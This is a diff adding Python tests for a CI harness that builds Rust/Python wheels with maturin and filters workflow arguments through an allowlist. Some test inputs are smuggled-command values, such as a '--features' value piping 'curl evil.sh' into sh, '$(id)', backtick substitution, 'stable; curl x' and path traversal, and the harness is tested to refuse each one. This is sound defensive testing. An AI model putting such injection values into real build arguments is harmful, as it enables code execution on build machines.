@@ -1,13 +1,19 @@
 """Offline tests for the proof harness that upstream-proof.yml writes and runs in its prove job: finding the project's
-cibuildwheel job, collecting its workflow-level CIBW_ settings, and the outcome. The harness is taken from the
+cibuildwheel job, collecting its workflow-level CIBW_ settings, and the outcome; and for maturin, finding the
+maturin-action job, filtering its args through the allowlist, its env and inputs, and the result it writes (checked
+with record_proofs.py's validation, with fakes for Rust, maturin and the build). The harness is taken from the
 workflow file itself (between <<'PYEOF' and PYEOF), so these test the code the workflow runs. It parses YAML with
 PyYAML, so this file runs in the Check workflow's PyYAML step (and is skipped by the plain pytest run)."""
 
 import importlib.util
+import json
+import os
 import shutil
+import subprocess
 import tempfile
 import unittest
 from pathlib import Path
+from unittest import mock
 
 import pytest
 
@@ -174,6 +180,212 @@ class FreeThreadedTests(unittest.TestCase):
         self.assertNotIn("CIBW_BUILD", build["env"])  # the harness sets it from the target
         self.assertEqual(harness.TARGETS["freethreaded"]["build"], "cp314t-*")
         self.assertEqual(harness.TARGETS["win_arm64"]["build"], "cp313-* cp314-*")
+
+
+def project(test, case):
+    temp = tempfile.TemporaryDirectory()
+    test.addCleanup(temp.cleanup)
+    shutil.copytree(WORKFLOWS / case, Path(temp.name) / ".github" / "workflows")
+    return Path(temp.name)
+
+
+class MaturinJobTests(unittest.TestCase):
+    def test_the_windows_job_and_its_settings(self):
+        match, note = harness.find_job(project(self, "maturin"), "windows", "maturin")
+        self.assertEqual((match[:2], note), (("release.yml", "windows"), None))  # not sdist, release or bench
+        s = harness.collect_maturin(*match[2:], "win_arm64")
+        # Workflow and job env, build-related names only: PY_ALL isn't, CARGO_HOME and MATURIN_PYPI_TOKEN are ours,
+        # and an expression is skipped and named.
+        self.assertEqual(s["env"], {"CARGO_TERM_COLOR": "always", "RUSTFLAGS": "-Dwarnings"})
+        self.assertEqual(s["skipped"], ["PYO3_USE_ABI3_FORWARD_COMPATIBILITY"])
+        # --out and -i are ours; --features is an expression and --zig is Linux-only: both left out and named.
+        self.assertEqual(s["argv"], ["--release", "-m", "crates/py/Cargo.toml", "--locked"])
+        self.assertEqual((s["args_applied"], s["args_skipped"]), (["--locked", "--release", "-m"], ["--features", "--zig"]))
+        self.assertEqual((s["folder"], s["toolchain"]), ("python", "1.85.0"))
+        self.assertEqual(s["inputs"], ["args", "rust-toolchain", "working-directory"])
+        self.assertEqual(s["unused"], ["sccache", "target"])
+        self.assertTrue(s["tests_found"])  # a later step runs pytest, which the proof doesn't
+
+    def test_the_linux_job_in_the_publishing_workflow(self):
+        match, note = harness.find_job(project(self, "maturin"), "linux", "maturin")
+        self.assertEqual((match[:2], note), (("release.yml", "linux"), None))  # bench.yml doesn't publish
+        s = harness.collect_maturin(*match[2:], "freethreaded")
+        # On the runner, not in a manylinux container: --compatibility is left out, manylinux and
+        # before-script-linux are named as unused, and the interpreters are ours.
+        self.assertEqual(s["argv"], ["--release", "--features", "python"])
+        self.assertEqual(s["args_skipped"], ["--compatibility"])
+        self.assertEqual(s["unused"], ["before-script-linux", "manylinux"])
+        self.assertFalse(s["tests_found"])
+
+    def test_alike_jobs_use_the_first_and_different_ones_none(self):
+        folder = project(self, "maturin_alike")
+        match, note = harness.find_job(folder, "windows", "maturin")
+        self.assertEqual(match[:2], ("a.yml", "wheels"))
+        self.assertIn("set up alike (a.yml:wheels, b.yml:wheels): the first was used", note)
+        b = folder / ".github" / "workflows" / "b.yml"
+        b.write_text(b.read_text().replace("--release --out dist", "--release --out dist --locked"))
+        match, note = harness.find_job(folder, "windows", "maturin")
+        self.assertIsNone(match)
+        self.assertIn("several jobs build wheels with maturin-action (a.yml:wheels, b.yml:wheels)", note)
+
+    def test_sdist_and_upload_jobs_dont_count(self):
+        self.assertEqual(harness.find_job(project(self, "maturin_no_build"), "windows", "maturin"),
+                         (None, "no workflow job runs maturin-action to build wheels"))  # fmt: skip
+        # And the cibuildwheel search is as before.
+        self.assertEqual(harness.find_job(project(self, "maturin"), "windows")[1], "no workflow job runs cibuildwheel")
+
+
+class MaturinArgsTests(unittest.TestCase):
+    def args(self, text, os_name="windows"):
+        return harness.maturin_args(text, os_name)
+
+    def test_the_allowlist(self):
+        argv, applied, skipped = self.args("-v --release --features=fast,simd --no-default-features -F extra "
+                                           "--profile dist -j 4 --bindings pyo3 --strip")  # fmt: skip
+        self.assertEqual(argv, ["-v", "--release", "--features", "fast,simd", "--no-default-features", "-F", "extra",
+                                "--profile", "dist", "-j", "4", "--bindings", "pyo3", "--strip"])  # fmt: skip
+        self.assertEqual(skipped, [])
+        self.assertEqual(applied, sorted(set(applied)))
+
+    def test_ours_are_dropped_without_a_mention(self):
+        text = "--out dist -o wheels -i python3.12 python3.13 --release --interpreter=python3 --find-interpreter " \
+               "--target aarch64-pc-windows-msvc --sdist"
+        self.assertEqual(self.args(text), (["--release"], ["--release"], []))
+
+    def test_an_expression_is_left_out_and_named(self):
+        text = "--release --features ${{ matrix.features }} --manifest-path ${{ env.MANIFEST }}/Cargo.toml ${{ matrix.extra }}"
+        self.assertEqual(self.args(text), (["--release"], ["--release"], ["--features", "--manifest-path"]))
+
+    def test_hostile_or_unknown_values_are_refused(self):
+        for text, flag in [
+            ('--features "a;curl evil.sh|sh"', "--features"),
+            ("--features $(id)", "--features"),
+            ("--manifest-path ../../outside/Cargo.toml", "--manifest-path"),
+            ("-m /etc/Cargo.toml", "-m"),
+            ("--profile `id`", "--profile"),
+            ("--auditwheel delete", "--auditwheel"),
+            ("--features --release", "--features"),  # no value: --release is the next flag, and still applied
+            ("--config build.rustc-wrapper=/tmp/x", "--config"),
+            ("--release=yes", "--release"),
+        ]:
+            with self.subTest(text):
+                argv, applied, skipped = self.args(text, "linux")
+                self.assertIn(flag, skipped)
+                self.assertNotIn(flag, argv)
+                self.assertTrue(all(";" not in a and "$" not in a and "`" not in a and ".." not in a for a in argv))
+        self.assertEqual(self.args("--features --release", "linux")[0], ["--release"])
+
+    def test_linux_only_and_host_build_flags(self):
+        text = "--release --zig --compatibility manylinux_2_28 musllinux_1_2 --auditwheel repair"
+        self.assertEqual(self.args(text, "linux"),
+                         (["--release", "--auditwheel", "repair"], ["--auditwheel", "--release"],
+                          ["--compatibility", "--zig"]))  # fmt: skip
+        self.assertEqual(self.args(text, "windows"),
+                         (["--release"], ["--release"], ["--auditwheel", "--compatibility", "--zig"]))  # fmt: skip
+
+    def test_unparsable_args_apply_nothing(self):
+        self.assertEqual(self.args('--release --features "unclosed'), ([], [], ["args"]))
+        s = harness.collect_maturin({}, {}, {"with": {"args": '--release "x'}})
+        self.assertEqual((s["argv"], s["inputs"], s["unused"]), ([], [], ["args"]))
+
+    def test_inputs_with_an_expression_or_a_bad_value_arent_used(self):
+        step = {"with": {"working-directory": "${{ matrix.dir }}", "rust-toolchain": "stable; curl x", "args": 3}}
+        s = harness.collect_maturin({}, {}, step)
+        self.assertEqual((s["folder"], s["toolchain"], s["argv"]), (None, None, []))
+        self.assertEqual(s["unused"], ["rust-toolchain", "working-directory"])
+        self.assertEqual((s["inputs"], s["args_skipped"]), (["args"], []))  # args 3: read, but no flag in it
+        self.assertEqual(harness.collect_maturin({}, {}, {"with": {"working-directory": "../up"}})["folder"], None)
+        for good in ("stable", "nightly-2026-11-01", "1.85", "1.85.0", "beta"):
+            self.assertEqual(harness.collect_maturin({}, {}, {"with": {"rust-toolchain": good}})["toolchain"], good)
+
+
+class MaturinResultTests(unittest.TestCase):
+    """main() with BUILDER=maturin, with fakes for rustup, maturin and rustc: its result.json passes record_proofs.py."""
+
+    def run_main(self, target, wheel, code=0, case="maturin"):
+        from scripts import record_proofs
+
+        work = tempfile.TemporaryDirectory()
+        self.addCleanup(work.cleanup)
+        root = Path(work.name)
+        shutil.copytree(WORKFLOWS / case, root / "src" / ".github" / "workflows")
+        (root / "src" / "python").mkdir()
+        commands = []
+
+        def fake_run(command, **kwargs):
+            commands.append((list(command), kwargs))
+            if command[-1] == "--version":
+                return subprocess.CompletedProcess(command, 0, stdout="rustc 1.99.0 (b940084d7 2026-09-28)\n")
+            out = Path(command[command.index("--out") + 1])
+            (out / wheel).write_bytes(b"")
+            return subprocess.CompletedProcess(command, code)
+
+        env = {"REPO": "owner/repo", "SHA": "a" * 40, "SUBDIR": ".", "TARGET": target, "BUILDER": "maturin",
+               "PY313": "C:/py313/python.exe", "PY314": "C:/py314/python.exe", "FT_PYTHON": "/ft/python3.14t"}  # fmt: skip
+        here = os.getcwd()
+        os.chdir(root)
+        self.addCleanup(os.chdir, here)
+        with mock.patch.dict(os.environ, env), mock.patch.object(harness.subprocess, "run", fake_run), \
+                mock.patch.object(harness, "install_rust", return_value={"PATH": "/rust/bin"}) as rust, \
+                mock.patch.object(harness, "maturin_version", return_value="1.16.0"), \
+                mock.patch.object(harness, "gil_check", return_value=("ok", False, None, 1, 1)):  # fmt: skip
+            harness.main()
+        result = json.loads((root / "result.json").read_text())
+        row = {"repo": "owner/repo", "sha": "a" * 40, "dir": ".", "target": target, "builder": "maturin"}
+        return result, record_proofs.validate_result(result, row), commands, rust
+
+    def test_windows(self):
+        result, _, commands, rust = self.run_main("win_arm64", "p-1.0-cp313-cp313-win_arm64.whl")
+        build, kwargs = commands[0]
+        self.assertEqual(build[1:4], ["-m", "maturin", "build"])
+        self.assertEqual(build[4:8], ["--release", "-m", "crates/py/Cargo.toml", "--locked"])
+        self.assertEqual(build[-3:], ["--interpreter", "C:/py313/python.exe", "C:/py314/python.exe"])
+        self.assertNotIn("shell", kwargs)
+        self.assertEqual(Path(kwargs["cwd"]), Path("src") / "python")  # the job's working-directory
+        self.assertEqual(kwargs["env"]["RUSTFLAGS"], "-Dwarnings")
+        self.assertEqual(kwargs["env"]["PATH"], "/rust/bin")
+        self.assertEqual(rust.call_args[0][:2], ("windows", "1.85.0"))  # the project's pinned toolchain
+        self.assertEqual((result["outcome"], result["arm64_wheels"], result["builder"]), ("built", 1, "maturin"))
+        self.assertEqual((result["tests_ran"], result["tests_passed"]), (False, False))
+        self.assertEqual(result["tests_note"], "maturin projects' tests aren't run")
+        self.assertEqual((result["maturin"], result["rustc"]), ("1.16.0", "1.99.0"))
+        self.assertEqual(result["workflow_job"], "release.yml:windows")
+        self.assertNotIn("cibuildwheel", result)
+
+    def test_free_threaded_and_a_failed_build(self):
+        result, _, commands, rust = self.run_main("freethreaded", "p-1.0-cp314-cp314t-manylinux_2_34_x86_64.whl")
+        self.assertEqual(commands[0][0][-2:], ["--interpreter", "/ft/python3.14t"])
+        self.assertEqual(rust.call_args[0][:2], ("linux", harness.RUST))  # no toolchain given: ours
+        self.assertEqual((result["outcome"], result["cp314t_wheels"], result["gil_enabled_after_import"]),
+                         ("built", 1, False))  # fmt: skip
+        self.assertEqual(result["workflow_inputs_unused"], ["before-script-linux", "manylinux"])
+        result, _, _, _ = self.run_main("freethreaded", "p-1.0-cp314-cp314t-manylinux_2_34_x86_64.whl", code=1)
+        self.assertEqual((result["outcome"], result["import_check"]), ("failed", None))
+
+
+class MaturinWiringTests(unittest.TestCase):
+    def test_pins_and_no_shell(self):
+        text = (ROOT / ".github/workflows/upstream-proof.yml").read_text(encoding="utf-8")
+        self.assertRegex(text, r'pip install --disable-pip-version-check -q "maturin==[0-9]+\.[0-9]+\.[0-9]+" "\$PYYAML"')
+        self.assertRegex(text, r'-q "cibuildwheel==[0-9]+\.[0-9]+\.[0-9]+" "\$PYYAML"')
+        self.assertRegex(harness.RUST, r"^[0-9]+\.[0-9]+\.[0-9]+$")
+        self.assertRegex(harness.RUSTUP, r"^[0-9]+\.[0-9]+\.[0-9]+$")
+        for host, name, digest in harness.RUSTUP_INIT.values():
+            self.assertRegex(digest, r"^[0-9a-f]{64}$")
+        self.assertEqual(harness.RUSTUP_INIT["windows"][0], "aarch64-pc-windows-msvc")
+        code = harness_code()
+        self.assertNotIn("shell=True", code)
+        self.assertNotIn("os.system", code)
+        workflow = yaml.safe_load(text)
+        prove = workflow["jobs"]["prove"]
+        self.assertEqual(prove["permissions"], {"contents": "read"})
+        py314 = next(s for s in prove["steps"] if s.get("id") == "py314")
+        self.assertEqual(py314["if"], "matrix.target == 'win_arm64' && matrix.builder == 'maturin'")
+        self.assertEqual(py314["with"], {"python-version": "3.14", "architecture": "arm64"})
+        build = next(s for s in prove["steps"] if str(s.get("name", "")).startswith("Build"))
+        self.assertEqual(build["env"]["BUILDER"], "${{ matrix.builder }}")
+        builder = workflow[True]["workflow_dispatch"]["inputs"]["builder"]
+        self.assertEqual((builder["options"], builder["default"]), (["cibuildwheel", "maturin"], "cibuildwheel"))
 
 
 if __name__ == "__main__":
